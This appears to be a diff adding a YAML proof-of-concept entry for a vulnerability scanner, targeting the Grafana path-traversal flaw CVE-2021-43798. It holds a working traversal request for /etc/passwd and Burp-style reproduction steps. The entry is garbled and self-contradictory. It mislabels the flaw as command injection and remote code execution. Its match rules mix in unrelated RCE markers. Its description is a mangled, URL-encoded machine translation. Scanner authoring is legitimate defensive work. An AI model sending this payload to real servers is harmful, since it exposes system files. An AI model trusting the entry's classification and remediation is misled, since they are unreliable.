@@ -1,0 +1,110 @@
+Id:
+VulnIde: 'vuln-Tss-5906'
+Name: 'Grafana 路径遍历漏洞（CVE-2021-43798）'
+CVEId: 'CVE-2021-43798'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/public/plugins/alertlist/../../../../../../../../etc/passwd'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      Then send to intruder
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Grafana 路径遍历漏洞（CVE-2021-43798）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EUTE-2021-43798%3C/h1%3E
+  %3Cp%3EGrafana版本8.0.0-beta1到8.3.0（补丁版本除外）容易受到目录穿越的攻击，允许访问本地文件%3C/p%3E
+  %3Cp%3EGrafana是一个用于监控和可观察性的开源平台。Grafana版本8.0.0-beta1到8.3.0（补丁版本除外）容易受到目录穿越的攻击，允许访问本地文件。易受攻击的URL路径是：'/<grafana_host_url>public/plugins//'，其中是任何已安装插件的插件ID。Grafana Cloud从来都不是脆弱的。建议用户升级到已打补丁的版本8.0.7、8.1.8、8.2.7或8.3.1。GitHub安全咨询包含有关易受攻击的URL路径、缓解措施和披露时间轴的更多信息。%3C/p%3E
+  %3Cp%3E** 使用Burp套件 **%3C/p%3E
+  %3Cp%3E将GET发送到转发器%3C/p%3E
+  %3Cp%3EGET /public/plugins/alertlist/../../等/passWD HTTP/1.1%3C/p%3E
+  %3Cp%3E然后发送给入侵者%3Cbr%3E
+  GET /public/plugins/alertlist/../../等/passWD HTTP/1.1%3C/p%3E
+  %3Cp%3E使用狙击手进行攻击%3Cbr%3E
+  来自github的有效负载副本https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Directory%20Traversal%3C/p%3E
+  %3Cp%3E付费加载处理%3Cbr%3E
+  将[{FILE]}替换为{flag. text}%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # CVE-2021-43798
+  Grafana versions 8.0.0-beta1 through 8.3.0 (except for patched versions) iss vulnerable to directory traversal, allowing access to local files
+  Grafana is an open-source platform for monitoring and observability. Grafana versions 8.0.0-beta1 through 8.3.0 (except for patched versions) iss vulnerable to directory traversal, allowing access to local files. The vulnerable URL path is: `<grafana
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-10682）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110682
+  https://github.com/Iris288/CVE-2021-43798
+  https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Directory%20Traversal%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Grafana 路径遍历漏洞（CVE-2021-43798）
+    Description: |
+      【语料描述】Grafana 路径遍历漏洞（CVE-2021-43798）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EUTE-2021-43798%3C/h1%3E
+      %3Cp%3EGrafana版本8.0.0-beta1到8.3.0（补丁版本除外）容易受到目录穿越的攻击，允许访问本地文件%3C/p%3E
+      %3Cp%3EGrafana是一个用于监控和可观察性的开源平台。Grafana版本8.0.0-beta1到8.3.0（补丁版本除外）容易受到目录穿越的攻击，允许访问本地文件。易受攻击的URL路径是：'/<grafana_host_url>public/plugins//'，其中是任何已安装插件的插件ID。Grafana Cloud从来都不是脆弱的。建议用户升级到已打补丁的版本8.0.7、8.1.8、8.2.7或8.3.1。GitHub安全咨询包含有关易受攻击的URL路径、缓解措施和披露时间轴的更多信息。%3C/p%3E
+      %3Cp%3E** 使用Burp套件 **%3C/p%3E
+      %3Cp%3E将GET发送到转发器%3C/p%3E
+      %3Cp%3EGET /public/plugins/alertlist/../../等/passWD HTTP/1.1%3C/p%3E
+      %3Cp%3E然后发送给入侵者%3Cbr%3E
+      GET /public/plugins/alertlist/../../等/passWD HTTP/1.1%3C/p%3E
+      %3Cp%3E使用狙击手进行攻击%3Cbr%3E
+      来自github的有效负载副本https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Directory%20Traversal%3C/p%3E
+      %3Cp%3E付费加载处理%3Cbr%3E
+      将[{FILE]}替换为{flag. text}%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # CVE-2021-43798
+      Grafana versions 8.0.0-beta1 through 8.3.0 (except for patched versions) iss vulnerable to directory traversal, allowing access to local files
+      Grafana is an open-source platform for monitoring and observability. Grafana versions 8.0.0-beta1 through 8.3.0 (except for patched versions) iss vulnerable to directory traversal, allowing access to local files. The vulnerable URL path is: `<grafana
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-10682）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-10682)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-10682). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
